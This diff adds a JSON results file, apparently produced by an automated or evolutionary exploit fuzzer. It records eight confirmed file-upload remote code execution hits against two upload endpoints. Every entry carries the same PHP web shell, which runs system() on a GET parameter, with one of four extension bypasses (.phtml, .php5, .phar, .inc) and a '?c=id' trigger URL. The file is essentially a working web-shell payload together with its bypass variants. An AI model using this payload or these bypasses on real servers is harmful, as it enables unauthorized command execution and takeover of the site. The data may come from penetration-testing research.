@@ -1,0 +1,114 @@
+[
+  {
+    "payload": "UPLOAD:test.phtml \u2192 /uploads/test.phtml?c=id",
+    "endpoint": "/?action=upload",
+    "param": "file",
+    "vuln_type": "file_upload",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "extension_bypass:.phtml"
+    ],
+    "parent_payload": "<?php system($_GET[\"c\"]); ?>",
+    "generation": 0,
+    "discovery_time": 1775324237.1828961
+  },
+  {
+    "payload": "UPLOAD:test.php5 \u2192 /uploads/test.php5?c=id",
+    "endpoint": "/?action=upload",
+    "param": "file",
+    "vuln_type": "file_upload",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "extension_bypass:.php5"
+    ],
+    "parent_payload": "<?php system($_GET[\"c\"]); ?>",
+    "generation": 0,
+    "discovery_time": 1775324237.192728
+  },
+  {
+    "payload": "UPLOAD:test.phar \u2192 /uploads/test.phar?c=id",
+    "endpoint": "/?action=upload",
+    "param": "file",
+    "vuln_type": "file_upload",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "extension_bypass:.phar"
+    ],
+    "parent_payload": "<?php system($_GET[\"c\"]); ?>",
+    "generation": 0,
+    "discovery_time": 1775324237.201617
+  },
+  {
+    "payload": "UPLOAD:test.inc \u2192 /uploads/test.inc?c=id",
+    "endpoint": "/?action=upload",
+    "param": "file",
+    "vuln_type": "file_upload",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "extension_bypass:.inc"
+    ],
+    "parent_payload": "<?php system($_GET[\"c\"]); ?>",
+    "generation": 0,
+    "discovery_time": 1775324237.208791
+  },
+  {
+    "payload": "UPLOAD:test.phtml \u2192 /uploads/test.phtml?c=id",
+    "endpoint": "/?action=files",
+    "param": "file",
+    "vuln_type": "file_upload",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "extension_bypass:.phtml"
+    ],
+    "parent_payload": "<?php system($_GET[\"c\"]); ?>",
+    "generation": 0,
+    "discovery_time": 1775324239.458247
+  },
+  {
+    "payload": "UPLOAD:test.php5 \u2192 /uploads/test.php5?c=id",
+    "endpoint": "/?action=files",
+    "param": "file",
+    "vuln_type": "file_upload",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "extension_bypass:.php5"
+    ],
+    "parent_payload": "<?php system($_GET[\"c\"]); ?>",
+    "generation": 0,
+    "discovery_time": 1775324239.46789
+  },
+  {
+    "payload": "UPLOAD:test.phar \u2192 /uploads/test.phar?c=id",
+    "endpoint": "/?action=files",
+    "param": "file",
+    "vuln_type": "file_upload",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "extension_bypass:.phar"
+    ],
+    "parent_payload": "<?php system($_GET[\"c\"]); ?>",
+    "generation": 0,
+    "discovery_time": 1775324239.476181
+  },
+  {
+    "payload": "UPLOAD:test.inc \u2192 /uploads/test.inc?c=id",
+    "endpoint": "/?action=files",
+    "param": "file",
+    "vuln_type": "file_upload",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "extension_bypass:.inc"
+    ],
+    "parent_payload": "<?php system($_GET[\"c\"]); ?>",
+    "generation": 0,
+    "discovery_time": 1775324239.4848
+  }
+]
